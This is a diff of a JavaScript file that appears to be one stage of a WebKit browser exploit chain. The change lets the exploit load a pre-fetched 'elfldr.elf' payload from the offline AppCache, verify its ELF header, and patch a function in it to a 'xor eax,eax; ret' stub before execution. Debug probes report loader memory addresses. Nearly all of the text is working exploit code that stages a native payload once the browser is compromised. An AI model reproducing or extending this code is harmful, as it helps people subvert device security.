@@ -6309,7 +6309,10 @@ probePost('p12esc2-pa-ready', `lastWr=0x${p12KpRb.toString(16)}|args=0x${(stage.
 // the first candidate that returns a real ELF (magic 7f 45 4c 46), so a 404 HTML
 // page (which would also have a 200 on some hosts) is skipped, not mistaken for it.
 p12ElfBin = ''; p12XhrStatus = 0; var p12ElfUrlUsed = '';
-var p12ElfCandidates = ['elfldr.elf', './elfldr.elf', '/elfldr.elf', '../elfldr.elf'];
+// Offline AppCache: use the async pre-fetched bytes from main.js when
+// present — sync XHR is not served from the AppCache by this WebKit.
+var p12ElfPrefetched = (typeof window !== 'undefined' && window.P12_ELFDR_PREFETCH && window.P12_ELFDR_PREFETCH.length > 0x1000 && window.P12_ELFDR_PREFETCH[0] === 0x7f && window.P12_ELFDR_PREFETCH[1] === 0x45 && window.P12_ELFDR_PREFETCH[2] === 0x4c && window.P12_ELFDR_PREFETCH[3] === 0x46) ? window.P12_ELFDR_PREFETCH : null;
+var p12ElfCandidates = p12ElfPrefetched ? [] : ['elfldr.elf', './elfldr.elf', '/elfldr.elf', '../elfldr.elf'];
 for (var p12Ci = 0; p12Ci < p12ElfCandidates.length; p12Ci++) {
   try {
     p12Xhr = new XMLHttpRequest();
@@ -6323,8 +6326,11 @@ for (var p12Ci = 0; p12Ci < p12ElfCandidates.length; p12Ci++) {
     p12ElfBin = p12Rt; p12ElfUrlUsed = p12ElfCandidates[p12Ci]; break;
   }
 }
+if (p12ElfPrefetched) { p12ElfRaw = p12ElfPrefetched; }
+else {
 p12ElfRaw = new Uint8Array(p12ElfBin.length);
 for (p12DumpI = 0; p12DumpI < p12ElfRaw.length; p12DumpI++) { p12XhrChar = p12ElfBin.charCodeAt(p12DumpI); p12ElfRaw[p12DumpI] = p12XhrChar >= 0xF780 ? (p12XhrChar - 0xF780 + 0x80) : (p12XhrChar & 0xff); }
+}
 probePost('p12esc2-elx-fetch', `url=${p12ElfUrlUsed || 'none'}|status=${p12XhrStatus}|len=${p12ElfRaw.length}|magic=${p12ElfRaw.length >= 4 ? (p12ElfRaw[0].toString(16) + p12ElfRaw[1].toString(16) + p12ElfRaw[2].toString(16) + p12ElfRaw[3].toString(16)) : 'NF'}|rx=0x${p12LdRx.toString(16)}|rw=0x${p12LdRw.toString(16)}`);
 if (p12ElfRaw.length > 0x1000 && p12ElfRaw[0] === 0x7f && p12ElfRaw[1] === 0x45 && p12ElfRaw[2] === 0x4c && p12ElfRaw[3] === 0x46) {
  if (p12PatchMain) { p12ElfRaw[0x4000] = 0x31; p12ElfRaw[0x4001] = 0xc0; p12ElfRaw[0x4002] = 0xc3; }
